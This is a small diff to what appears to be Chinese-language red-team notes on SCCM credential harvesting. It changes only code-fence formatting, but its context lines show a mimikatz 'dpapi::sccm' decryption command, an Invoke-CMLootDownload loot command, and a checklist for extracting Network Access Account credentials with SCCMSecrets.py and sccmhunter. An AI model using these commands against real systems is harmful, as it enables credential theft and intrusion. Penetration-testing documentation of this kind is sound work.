@@ -130,7 +130,7 @@ SharpDPAPI.exe SCCM
 
 ### mimikatz
 
-```
+```text
 # SCCM DPAPI 解密
 dpapi::sccm
 ```
@@ -214,7 +214,7 @@ Invoke-CMLootDownload -InventoryFile packages.txt -OutFolder ./loot/
 
 ## 凭证获取检查清单
 
-```
+```text
 [ ] 确认 MP 为 HTTP 还是 HTTPS
 [ ] 尝试 SCCMSecrets.py 注册新设备提取 NAA
 [ ] 尝试 sccmhunter http -auto
